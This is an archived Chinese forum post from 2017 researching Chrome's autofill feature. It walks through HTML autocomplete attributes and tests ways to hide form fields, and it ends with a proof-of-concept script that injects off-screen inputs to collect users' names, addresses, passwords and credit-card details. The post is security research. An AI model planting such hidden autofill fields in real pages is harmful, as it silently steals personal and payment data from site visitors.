@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Chrome中“自动填充”安全性研究</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Chrome中“自动填充”安全性研究</h1>
+
+<div class="meta">
+
+作者：王松_Striker
+
+<br>
+
+发布时间：2017-01-30 23:29:46
+
+<br>
+
+浏览：5029
+
+&nbsp;&nbsp;
+
+评论：19
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Chrome中“自动填充”安全性研究</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-01-30 23:29:46</span>
+<span class="meta_comments"><a href="articles-37982.html#comments">19</a></span>
+                        <span class="meta_author"><a href="members-profile-10866.html" title="王松_Striker" rel="author" class="article-meta-data"><i class="fa fa-user"></i>王松_Striker</a></span>
+                        <span class="meta_eyes">5029</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">昨天看到了一篇关于Chrome自动填充安全相关的文章。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">文章中提到：“<strong>自动填充是个非常方便地浏览器特性，不过该特性在 Chrome 上也会存在一定的信息泄露的风险。Chrome 最近才修复了某个久负盛名漏洞。简单而言，黑客能够利用自动填充窃取你并不想提交给该网站的信息</strong>”</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">效果如下图：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1701/1701302330c9e2c39c8fdec75f.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1701/1701302330c9e2c39c8fdec75f.gif" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#555555"><font face="&amp;quot; ">并提供了一段js来演示漏洞：</font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#555555"><font face="&amp;quot; "></font></font></p><div id="code0"><pre><font color="#555555"><font face="&amp;quot; "><code class="javascript">var autocompletes = ['name', 'honorific-prefix', 'given-name',<br>
+&nbsp;&nbsp;'additional-name', 'family-name', 'honorific-suffix',<br>
+&nbsp;&nbsp;'nickname', 'username', 'new-password',<br>
+&nbsp;&nbsp;'current-password', 'organization-title', 'organization',<br>
+&nbsp;&nbsp;'street-address', 'address-line1', 'address-line2',<br>
+&nbsp;&nbsp;'address-line3', 'address-level4', 'address-level3',<br>
+&nbsp;&nbsp;'address-level2', 'address-level1', 'country',<br>
+&nbsp;&nbsp;'country-name', 'postal-code', 'cc-name', 'cc-given-name',<br>
+&nbsp;&nbsp;'cc-additional-name', 'cc-family-name', 'cc-exp',<br>
+&nbsp;&nbsp;'cc-exp-month', 'cc-exp-year', 'cc-csc', 'cc-type',<br>
+&nbsp;&nbsp;'transaction-currency', 'transaction-amount',<br>
+&nbsp;&nbsp;'language', 'bday', 'bday-day', 'bday-month',<br>
+&nbsp;&nbsp;'bday-year', 'sex', 'url', 'photo', 'tel',<br>
+&nbsp;&nbsp;'tel-country-code', 'tel-national',<br>
+&nbsp;&nbsp;'tel-area-code', 'tel-local', 'tel-local-prefix',<br>
+&nbsp;&nbsp;'tel-local-suffix', 'tel-extension', 'impp'<br>
+];<br>
+<br>
+emailField.addEventListener('focus', function() {<br>
+&nbsp;&nbsp;var wrap = autocompletes.reduce(function(wrapper, field) {<br>
+&nbsp; &nbsp; var input = document.createElement('input');<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; // Make them not focussable<br>
+&nbsp; &nbsp; input.tabIndex = -1;<br>
+&nbsp; &nbsp; input.autocomplete = field;<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; wrapper.appendChild(input);<br>
+&nbsp; &nbsp; return wrapper;<br>
+&nbsp;&nbsp;}, document.createElement('div'));<br>
+<br>
+&nbsp;&nbsp;// Hide the wrapper<br>
+&nbsp;&nbsp;wrap.classList.add('hidden');<br>
+&nbsp;&nbsp;form.appendChild(wrap);<br>
+<br>
+&nbsp;&nbsp;// Inject the autocompletes once<br>
+&nbsp;&nbsp;this.removeEventListener('focus', arguments.callee);<br>
+});</code></font></font></pre></div><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">我在测试以后并没有成功复现该漏洞（因为只提供了js代码，html并没有提供，稍微改了改代码也没有达到想要实现的效果）。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">但是通过上述js代码，基本能看出来是什么样的原理。</p><br>
+<strong>autocomplete</strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">html中要实现浏览器中的表单自动填充主要依靠于autocomplete属性。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">起初autocomplete属性只支持on或off。比如下面代码：</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code1"><pre><code class="xhtml">&lt;form action="demo_form.asp" method="get" autocomplete="on"&gt;<br>
+&nbsp;&nbsp;First name:&lt;input type="text" name="fname" /&gt;&lt;br /&gt;<br>
+&nbsp;&nbsp;Last name: &lt;input type="text" name="lname" /&gt;&lt;br /&gt;<br>
+&nbsp;&nbsp;E-mail: &lt;input type="email" name="email" autocomplete="off" /&gt;&lt;br /&gt;<br>
+&nbsp;&nbsp;&lt;input type="submit" /&gt;<br>
+&lt;/form&gt;</code></pre></div><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#555555"><font face="&amp;quot; ">如上代码对开启了整个表单的</font></font>autocomplete<font color="#555555"><font face="&amp;quot; ">却对</font></font>email<font color="#555555"><font face="&amp;quot; ">关闭了</font></font>autocomplete<font color="#555555"><font face="&amp;quot; ">，所以我们在点击非</font></font>email<font color="#555555"><font face="&amp;quot; ">的其他表单即可打开自动填充功能：</font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#555555"><font face="&amp;quot; "></font></font></p><div class="wp-caption aligncenter"><font color="#555555"><font face="&amp;quot; "><a href="https://www.t00ls.com/attachments/month_1701/17013023320f85df7ed1d53d94.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1701/17013023320f85df7ed1d53d94.jpg" class="size-full visible animated" width="480px"></a></font></font></div><font color="#555555"><font face="&amp;quot; "><br>
+</font></font><p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#555555"><font face="&amp;quot; ">但在email中却不能展开自动填充功能：</font></font></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#555555"><font face="&amp;quot; "></font></font></p><div class="wp-caption aligncenter"><font color="#555555"><font face="&amp;quot; "><a href="https://www.t00ls.com/attachments/month_1701/1701302332d0242610565a934f.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1701/1701302332d0242610565a934f.jpg" class="size-full visible animated" width="480px"></a></font></font></div><font color="#555555"><font face="&amp;quot; "><br>
+</font></font><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#555555"><font face="&amp;quot; "><br>
+</font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">后来HTML5标准加入了对autocomplete的支持，并且给autocomplete加入了更多的标示符，以保证让浏览器准确的知道哪些信息对应着表单里的哪些字段。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">比如如下代码：</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code2"><pre><code>&lt;!DOCTYPE html&gt;<br>
+&lt;html&gt;<br>
+&nbsp; &nbsp; &lt;head&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;meta charset="utf-8"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;title&gt;Browser autofill security&lt;/title&gt;<br>
+&nbsp; &nbsp; &lt;/head&gt;<br>
+&nbsp; &nbsp; &lt;body&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;fieldset&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;legend&gt;My Shop&lt;/legend&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;p&gt; &lt;label&gt; 姓名:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;input name=rc autocomplete="section-red shipping name"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;p&gt; &lt;label&gt; 地址:&nbsp; &nbsp;&nbsp;&nbsp;&lt;textarea name=ra autocomplete="section-red shipping street-address"&gt;&lt;/textarea&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;p&gt; &lt;label&gt; 城市:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;input name=rc autocomplete="section-red shipping address-level2"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;p&gt; &lt;label&gt; 邮政编码: &lt;input name=rp autocomplete="section-red shipping postal-code"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;/fieldset&gt;<br>
+&nbsp; &nbsp; &lt;/body&gt;<br>
+&lt;/html&gt;</code></pre></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">我在autocomplete属性中写入了语义化的字符，比如name、street-address等。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">浏览器即可准确的把相应的信息填入到相应的表单中。</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1701/1701302334873b0491b9214bd6.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1701/1701302334873b0491b9214bd6.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<strong>恶意利用</strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">如果能在用户不知情的情况下，拿到用户浏览器存储的其他信息，即可造成很可怕的后果，那么我们就得让用户看不见我们的输入框就好了。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">通过如上demo我们可以发现，当我们选择自动填充以后，chrome不仅会把当前表单字段填充到input中，也会把其他表单字段填充到input中。</p><strong>type=hidden</strong><p style="line-height: 30px; text-indent: 2em; text-align: left;">那么如果我们写一些type为hidden的input标签，并且加上autocomplete属性，chrome是否会自动补上带有hidden属性的input标签的信息呢呢。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">我们使用如下代码：</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code3"><pre><code>&lt;!DOCTYPE html&gt;<br>
+&lt;html&gt;<br>
+&nbsp; &nbsp; &lt;head&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;meta charset="utf-8"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;title&gt;Browser autofill security&lt;/title&gt;<br>
+&nbsp; &nbsp; &lt;/head&gt;<br>
+&nbsp; &nbsp; &lt;body&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;form action="" method="post"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;fieldset&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;legend&gt;My Shop&lt;/legend&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;p&gt; &lt;label&gt; 姓名:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;input type="hidden" name=rc autocomplete="section-red shipping name"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;p&gt; &lt;label&gt; 地址:&nbsp; &nbsp;&nbsp;&nbsp;&lt;textarea name=ra autocomplete="section-red shipping street-address"&gt;&lt;/textarea&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;p&gt; &lt;label&gt; 城市:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;input name=rc autocomplete="section-red shipping address-level2"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;p&gt; &lt;label&gt; 邮政编码: &lt;input name=rp autocomplete="section-red shipping postal-code"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;p&gt; &lt;label&gt;&nbsp;&nbsp;&lt;input type="submit" value="submit"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;/fieldset&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;/form&gt;<br>
+&nbsp; &nbsp; &lt;/body&gt;<br>
+&lt;/html&gt;</code></pre></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#555555"><font face="&amp;quot ">我们将第一个姓名字段设置为</font></font>hidden<font color="#555555"><font face="&amp;quot ">，然后使用自动填充，并且提交表单，查看请求包：</font></font></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><br>
+</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><font color="#555555"><font face="&amp;quot "></font></font></p><div class="wp-caption aligncenter"><font color="#555555"><font face="&amp;quot "><a href="https://www.t00ls.com/attachments/month_1701/1701302335c7a6062102161b69.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1701/1701302335c7a6062102161b69.jpg" class="size-full visible animated" width="480px"></a></font></font></div><font color="#555555"><font face="&amp;quot "><br>
+</font></font><p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;"><br>
+</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">发现type属性为hidden的表单并没有获取到，但其他非hiddend的信息都拿到了。</p>display:none;<p style="line-height: 30px; text-indent: 2em; text-align: left;">既然type设置成hidden浏览器不给信息，那么我们如果让这个input表单让用户看不见，但浏览器认识呢？比如如下代码：</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code4"><pre><code>&lt;!DOCTYPE html&gt;<br>
+&lt;html&gt;<br>
+&nbsp; &nbsp; &lt;head&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;meta charset="utf-8"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;title&gt;Browser autofill security&lt;/title&gt;<br>
+&nbsp; &nbsp; &lt;/head&gt;<br>
+&nbsp; &nbsp; &lt;body&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;form action="" method="post"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;fieldset&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;legend&gt;My Shop&lt;/legend&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;p&gt; &lt;label&gt; 姓名:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;input name=rc autocomplete="section-red shipping name"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;div style="display:none;"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;p&gt; &lt;label&gt;&lt;textarea name=ra autocomplete="section-red shipping street-address"&gt;&lt;/textarea&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;p&gt; &lt;label&gt;&lt;input name=rc autocomplete="section-red shipping address-level2"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;p&gt; &lt;label&gt;&lt;input name=rp autocomplete="section-red shipping postal-code"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;/div&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;p&gt; &lt;label&gt;&nbsp;&nbsp;&lt;input type="submit" value="submit"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;/fieldset&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;/form&gt;<br>
+&nbsp; &nbsp; &lt;/body&gt;<br>
+&lt;/html&gt;</code></pre></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">我们在表单外层放一个div,让整个div,display:none。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1701/17013023379b2ccd9db127f30c.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1701/17013023379b2ccd9db127f30c.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">然而也是不行的：</p><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1701/170130233751d6fa5b3504a8bd.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1701/170130233751d6fa5b3504a8bd.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">看来chrome已经在这里做了足够的手脚来防护这样的问题。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">其实在文章最初提供的js代码也是使用这样的方式来进行攻击的。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">看来现在已经被修复了。那么我们就没有其他办法实现了吗？</p>让用户看不见,浏览器认识的魔法<p style="line-height: 30px; text-indent: 2em; text-align: left;">我们现在要做的无疑是让浏览器认识且没有做防护，并且让用户看不见这个表单，我们的任务就达到了。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">这样的办法有很多，比如这样：</p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div id="code5"><pre><code>&lt;!DOCTYPE html&gt;<br>
+&lt;html&gt;<br>
+&nbsp; &nbsp; &lt;head&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;meta charset="utf-8"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;title&gt;Browser autofill security&lt;/title&gt;<br>
+&nbsp; &nbsp; &lt;/head&gt;<br>
+&nbsp; &nbsp; &lt;body&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;form action="" method="post"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;fieldset&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;legend&gt;My Shop&lt;/legend&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;p&gt; &lt;label&gt; 姓名:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;input name=rc autocomplete="section-red shipping name"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;div style="margin-left:-1000px;height:0px;"&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;p&gt; &lt;label&gt;&lt;textarea name=ra autocomplete="section-red shipping street-address"&gt;&lt;/textarea&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;p&gt; &lt;label&gt;&lt;input name=rc autocomplete="section-red shipping address-level2"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;p&gt; &lt;label&gt;&lt;input name=rp autocomplete="section-red shipping postal-code"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;/div&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; &lt;p&gt; &lt;label&gt;&nbsp;&nbsp;&lt;input type="submit" value="submit"&gt; &lt;/label&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&lt;/fieldset&gt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;&lt;/form&gt;<br>
+&nbsp; &nbsp; &lt;/body&gt;<br>
+&lt;/html&gt;</code></pre></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">效果如下：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1701/1701302338f5c9328dcd0e4a78.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1701/1701302338f5c9328dcd0e4a78.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><p style="line-height: 30px; text-indent: 2em; text-align: left;">成功：</p><p style="line-height: 30px; text-indent: 2em; text-align: left;"></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1701/17013023381f2f1667c7b93777.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1701/17013023381f2f1667c7b93777.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<p></p><br>
+<p style="line-height: 30px; text-indent: 2em; text-align: left;">实现让用户看不见，浏览器却认识的办法很多很多。</p><p style="line-height: 30px; text-indent: 2em; text-align: left;">比如上面的，比如脱离文档流，比如使用表单的所有东西设置成白色（让用户肉眼看不见即可），比如使用z-index调到下层，等等等等……</p><br>
+<br>
+<br>
+<br>
+最终，我写的POC：<br>
+<br>
+<div id="code6"><pre><code>var autocompletes = ['name', 'honorific-prefix', 'given-name',<br>
+&nbsp; &nbsp; 'additional-name', 'family-name', 'honorific-suffix',<br>
+&nbsp; &nbsp; 'nickname', 'username', 'new-password',<br>
+&nbsp; &nbsp; 'current-password', 'organization-title', 'organization',<br>
+&nbsp; &nbsp; 'street-address', 'address-line1', 'address-line2',<br>
+&nbsp; &nbsp; 'address-line3', 'address-level4', 'address-level3',<br>
+&nbsp; &nbsp; 'address-level2', 'address-level1', 'country',<br>
+&nbsp; &nbsp; 'country-name', 'postal-code', 'cc-name', 'cc-given-name',<br>
+&nbsp; &nbsp; 'cc-additional-name', 'cc-family-name', 'cc-exp',<br>
+&nbsp; &nbsp; 'cc-exp-month', 'cc-exp-year', 'cc-csc', 'cc-type',<br>
+&nbsp; &nbsp; 'transaction-currency', 'transaction-amount',<br>
+&nbsp; &nbsp; 'language', 'bday', 'bday-day', 'bday-month',<br>
+&nbsp; &nbsp; 'bday-year', 'sex', 'url', 'photo', 'tel',<br>
+&nbsp; &nbsp; 'tel-country-code', 'tel-national',<br>
+&nbsp; &nbsp; 'tel-area-code', 'tel-local', 'tel-local-prefix',<br>
+&nbsp; &nbsp; 'tel-local-suffix', 'tel-extension', 'impp'<br>
+&nbsp; &nbsp; ];<br>
+var myform = document.getElementsByTagName('form')[0];<br>
+var mydiv = document.createElement('div');<br>
+mydiv.style.marginLeft = "-1000px";<br>
+mydiv.style.height = "0";<br>
+mydiv.style.width = "0";<br>
+<br>
+for (x in autocompletes){<br>
+&nbsp; &nbsp; var tmpInput = document.createElement('input');<br>
+&nbsp; &nbsp; tmpInput.name = autocompletes[x];<br>
+&nbsp; &nbsp; tmpInput.autocomplete = autocompletes[x];<br>
+&nbsp; &nbsp; mydiv.appendChild(tmpInput);<br>
+}<br>
+<br>
+myform.appendChild(mydiv);</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/08/66_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-10866.html"><span>王松_Striker</span></a><span class="posts">8篇文章</span><span class="posts">110篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><a href="http://www.hackersb.cn" target="_blank">http://www.hackersb.cn</a></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/Striker2b" target="_blank"></a><li><a href="http://weibo.com/Striker2b" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/Striker2b" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
